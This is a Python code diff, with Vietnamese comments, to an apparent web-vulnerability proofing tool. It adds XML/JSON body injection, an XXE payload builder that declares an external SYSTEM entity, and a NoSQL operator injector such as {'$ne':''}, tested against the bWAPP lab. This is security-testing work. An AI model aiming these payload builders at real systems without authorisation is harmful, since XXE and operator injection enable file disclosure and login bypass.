@@ -8,7 +8,7 @@ import urllib.parse
 
 import httpx
 
-from webproof.models import InjectionPoint
+from webproof.models import InjectionPoint, BODY_MARKER
 import html as _html
 from urllib.parse import quote, quote_plus
 
@@ -19,13 +19,23 @@ def body(response: httpx.Response, limit: int = 256_000) -> str:
 
 
 def request_kwargs(ip: InjectionPoint, value: str) -> dict:
-    """Tạo kwargs cho httpx request dựa trên method của InjectionPoint."""
+    """Tạo kwargs cho httpx request dựa trên method của InjectionPoint.
+
+    Điểm chèn THÂN (XML/JSON): gửi khuôn thân thô với marker thay bằng payload,
+    kèm Content-Type. KHÔNG dùng params urlencoded — bề mặt tấn công nằm trong
+    thân có cấu trúc, không phải field form.
+    """
+    if ip.is_body_point:
+        marker = BODY_MARKER
+        raw = ip.body.replace(marker, value) if marker in ip.body else ip.body
+        headers = {"Content-Type": ip.content_type} if ip.content_type else {}
+        return {"content": raw.encode("utf-8"), "headers": headers}
     params = dict(ip.params)
     params[ip.param] = value
     method = ip.method.upper()
     if method == "GET":
         return {"params": params}
-    if method == "POST":
+    if method in ("POST", "PUT"):
         return {"data": params}
     raise ValueError(f"InjectionPoint.method không hỗ trợ: {ip.method!r}")
 
@@ -117,3 +127,39 @@ def marker_beyond_echo(body: str, marker: str, payload: str) -> bool:
         if not any(head.endswith(v) for v in variants):
             return True                  # có một chỗ KHÔNG phải in lại → thật
         start = at + 1
+
+
+_XML_ROOT_RE = re.compile(r'<\s*([A-Za-z_][\w:.-]*)')
+_XML_DECL_RE = re.compile(r'^\s*<\?xml[^>]*\?>', re.I)
+
+
+def xxe_body_payload(template: str, system_uri: str, *,
+                     entity: str = "wpxxe", prefix: str = "") -> str:
+    """Dựng payload XXE từ KHUÔN THÂN thật thay vì XML chung chung.
+
+    bWAPP xxe-2.php chỉ phản chiếu phần tử <login> trong khuôn <reset>...; gửi
+    <foo> chung thì không có gì được phản chiếu (đo 25/12/2026). Nên phải giữ
+    đúng khuôn, chỉ: (1) thêm DOCTYPE khai báo external entity với tên gốc khớp
+    phần tử gốc, (2) thay marker bằng ``prefix&entity;`` để entity được chèn
+    đúng chỗ được phản chiếu.
+    """
+    root = _XML_ROOT_RE.search(template)
+    root_name = root.group(1) if root else "foo"
+    doctype = (f'<?xml version="1.0"?><!DOCTYPE {root_name} '
+               f'[<!ENTITY {entity} SYSTEM "{system_uri}">]>')
+    injected = template.replace(BODY_MARKER, f"{prefix}&{entity};")
+    injected = _XML_DECL_RE.sub("", injected).lstrip()   # bỏ <?xml?> cũ, tránh lặp
+    return doctype + injected
+
+
+def json_operator_body(template: str, operator: str) -> str:
+    """Chèn một toán tử Mongo vào GIÁ TRỊ một field của khuôn JSON thật.
+
+    body_injection_variants đặt marker *trong* nháy: {"user":"__WP_INJECT__"}.
+    Để {"user":{"$ne":""}} hợp lệ thì phải thay CẢ token có nháy, không thay chuỗi
+    bên trong (thay ngây thơ sinh {"user":"{"$ne":""}"} → JSON vỡ). Đây là khác biệt
+    bản chất so với chèn chuỗi thường."""
+    quoted = f'"{BODY_MARKER}"'
+    if quoted in template:
+        return template.replace(quoted, operator)
+    return template.replace(BODY_MARKER, operator)
